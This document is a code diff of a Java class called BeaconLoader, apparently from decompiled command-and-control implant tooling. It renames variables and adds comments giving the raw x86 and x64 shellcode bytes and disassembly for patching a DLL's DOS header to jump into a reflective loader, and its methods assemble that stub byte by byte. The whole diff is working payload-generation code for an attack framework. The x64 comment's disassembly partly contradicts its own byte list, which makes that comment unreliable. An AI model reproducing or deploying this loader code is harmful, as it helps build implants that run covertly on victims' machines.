@@ -48,14 +48,40 @@ public class BeaconLoader {
         return var3;
     }
 
-    public static byte[] getDOSHeaderPatchX86(byte[] var0, int var1) {
-        return getDOSHeaderPatchX86(var0, var1, 1453503984);
+    public static byte[] getDOSHeaderPatchX86(byte[] magic, int entrypoint) {
+        return getDOSHeaderPatchX86(magic, entrypoint, 1453503984);
     }
 
-    public static byte[] getDOSHeaderPatchX86(byte[] var0, int var1, int var2) {
+    /*
+    https://github.com/WBGlIl/ReflectiveDLL_Patch/blob/master/ReflectiveDLL_Patch.py
+    ##############################x86
+    b"\x4D"
+    b"\x5A"
+    b"\xE8\x00\x00\x00\x00"
+    b"\x5B"
+    b"\x52"
+    b"\x45"
+    b"\x55"
+    b"\x89\xE5"
+    b"\x81\xC3" + offset_file +
+    b"\xFF\xD3"
+
+    # 4d                 dec ebp
+    # 5a                 pop edx
+    # e8 00 00 00 00     call 0
+    # 5b                 pop ebx
+    # 52                 push edx
+    # 45                 inc ebp
+    # 55                 push ebp
+    # 89 e5              mov ebp,esp
+    # 81 c3              add ebx, xxxx offset to ReflectiveLoader
+    # ff d3              call ebx
+    ##############################
+    */
+    public static byte[] getDOSHeaderPatchX86(byte[] magic, int var1, int var2) {
         Packer packer = new Packer();
         packer.little();
-        packer.append(var0);
+        packer.append(magic);
         packer.addByte(232);
         packer.addByte(0);
         packer.addByte(0);
@@ -69,7 +95,7 @@ public class BeaconLoader {
         packer.addByte(229);
         packer.addByte(129);
         packer.addByte(195);
-        packer.addInt(var1 - (5 + var0.length));
+        packer.addInt(var1 - (5 + magic.length));
         packer.addByte(255);
         packer.addByte(211);
         packer.addByte(104);
@@ -85,14 +111,38 @@ public class BeaconLoader {
         return packer.getBytes();
     }
 
-    public static byte[] getDOSHeaderPatchX64(byte[] var0, int var1) {
-        return getDOSHeaderPatchX64(var0, var1, 1453503984);
+
+    public static byte[] getDOSHeaderPatchX64(byte[] magic, int offset) {
+        return getDOSHeaderPatchX64(magic, offset, 1453503984);
     }
 
-    public static byte[] getDOSHeaderPatchX64(byte[] var0, int var1, int var2) {
+    /*
+    https://github.com/WBGlIl/ReflectiveDLL_Patch/blob/master/ReflectiveDLL_Patch.py
+    ##############################x64
+    b"\x4D\x5A"
+    b"\x41\x52"
+    b"\x55"
+    b"\x48\x89\xE5"
+    b"\xe8\x00\x00\x00\x00"
+    b"\x5b"
+    b"\x48\x81\xC3" + offset_file +
+    b"\xFF\xD3"
+
+    # 41 5a                   pop    r10
+    # 41 52                   push   r10
+    # 55                      push   rbp
+    # 48 89 e5                mov    rbp, rsp
+    # 48 83 ec 20             sub    rsp, 0x20
+    # e8 00 00 00 00          call   0
+    # 5b                      pop    rbx
+    # 48 81 c3 37 04 00 00    add    rbx, 0x437
+    # ff d3                   call   rbx
+    ##############################
+    */
+    public static byte[] getDOSHeaderPatchX64(byte[] magic, int offset, int entrypoint) {
         Packer packer = new Packer();
         packer.little();
-        packer.append(var0);
+        packer.append(magic);
         packer.addByte(85);
         packer.addByte(72);
         packer.addByte(137);
@@ -107,19 +157,19 @@ public class BeaconLoader {
         packer.addByte(72);
         packer.addByte(141);
         packer.addByte(29);
-        packer.addInt(-18 - var0.length);
+        packer.addInt(-18 - magic.length);
         packer.addByte(72);
         packer.addByte(137);
         packer.addByte(223);
         packer.addByte(72);
         packer.addByte(129);
         packer.addByte(195);
-        packer.addInt(var1);
+        packer.addInt(offset);
         packer.addByte(255);
         packer.addByte(211);
         packer.addByte(65);
         packer.addByte(184);
-        packer.addInt(var2);
+        packer.addInt(entrypoint);
         packer.addByte(104);
         packer.addByte(4);
         packer.addByte(0);
